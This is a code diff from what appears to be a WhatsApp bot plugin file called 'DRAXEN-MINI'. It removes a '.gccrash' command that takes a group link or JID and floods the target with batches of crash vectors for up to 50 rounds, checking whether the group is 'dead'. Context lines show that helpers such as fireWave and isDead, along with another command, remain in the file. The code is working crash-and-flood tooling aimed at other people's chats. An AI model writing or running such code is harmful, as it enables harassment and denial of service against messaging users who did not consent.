@@ -464,57 +464,7 @@ function buildBatch(vectors, repeatsPerVector = 1) {
     return batch;
 }
 
-// ══════════════════════════════════════════════════════════════════════════
-// COMMAND 1 — .gccrash
-// ══════════════════════════════════════════════════════════════════════════
-cmd({
-    pattern: "gccrash",
-    alias: ["crash", "crashgc", "gcboom"],
-    use: ".gccrash <group_link or JID>",
-    desc: "Ultra crash — 20 vectors, ultra fast.",
-    category: "owner",
-    react: "💀",
-    filename: __filename
-}, async (conn, mek, m, { from, q, reply }) => {
-    try {
-        if (!checkOwner(conn, m)) return reply("❌ Owner only command.");
-        if (!q) return reply("💀 Group link ya JID do!\nExample: .gccrash https://chat.whatsapp.com/XXXXX");
 
-        const target = await resolveJid(conn, q);
-        if (!target) return reply("❌ Invalid group link ya JID.");
-
-        const ROUNDS = 50;
-        let round = 0, dead = false;
-
-        const msg = await conn.sendMessage(from, {
-            text: `╭─❖ ᴅʀᴀxᴇɴ-ᴍɪɴɪ ❖─╮\n\n💀 *ULTRA CRASH*\n\n🎯 Target: ${target}\n⚡ Vectors: 20\n🔄 Rounds: ${ROUNDS}\n\n⏳ Starting...`
-        }, { quoted: mek });
-
-        while (!dead && round < ROUNDS) {
-            round++;
-            const batch = buildBatch(CRASH_VECTORS, 1);
-            await fireWave(conn, target, batch, 50, 25);
-            dead = await isDead(conn, target);
-
-            if (msg?.key && round % 3 === 0) {
-                await conn.sendMessage(from, {
-                    text: statusCard("ULTRA CRASH", target, round, ROUNDS, dead),
-                    edit: msg.key
-                }).catch(() => {});
-            }
-            if (!dead) await sleep(50);
-        }
-
-        const finalText = resultCard("ULTRA CRASH", target, round, dead);
-        if (msg?.key) await conn.sendMessage(from, { text: finalText, edit: msg.key }).catch(() => {});
-        else reply(finalText);
-    } catch (e) {
-        console.error("DRAXEN GCCRASH ERROR:", e.message);
-        reply(`❌ Error: ${e.message}`);
-    }
-});
-
-// ══════════════════════════════════════════════════════════════════════════
 // COMMAND 2 — .invc
 // ══════════════════════════════════════════════════════════════════════════
 cmd({
